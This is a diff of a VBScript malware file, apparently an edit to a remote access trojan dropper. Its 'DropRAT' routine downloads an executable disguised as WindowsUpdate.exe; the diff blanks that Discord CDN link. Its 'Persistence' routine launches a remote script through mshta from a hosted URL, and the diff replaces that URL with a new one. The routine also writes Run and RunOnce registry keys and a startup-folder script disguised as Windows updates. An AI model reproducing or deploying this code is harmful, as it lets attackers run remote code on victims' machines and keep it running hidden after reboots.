@@ -218,8 +218,7 @@ End Function
 
 ' --- RAT DROP ---
 Sub DropRAT(targetWH, sendRocket)
-    Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1577405083396739152/WindowsUpdate.exe?ex=6b107076&is=6b0f1ef6&hm=4bac4bc836d7a13d5b7e6599ecd2562570399318a0889f599961d97b73fd77de&"
-
+    Dim dl : dl = ""
     Dim tPath : tPath = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Microsoft\Windows"
     If Not fso.FolderExists(tPath) Then fso.CreateFolder tPath
     Randomize
@@ -279,7 +278,7 @@ End Sub
 ' --- Persistence ---
 Sub Persistence()
     On Error Resume Next
-    Dim payload : payload = "mshta https://tradestatus.up.railway.app/"
+    Dim payload : payload = "mshta https://xenzhub.app/"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
     Dim sp : sp = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\winupdate.vbs"
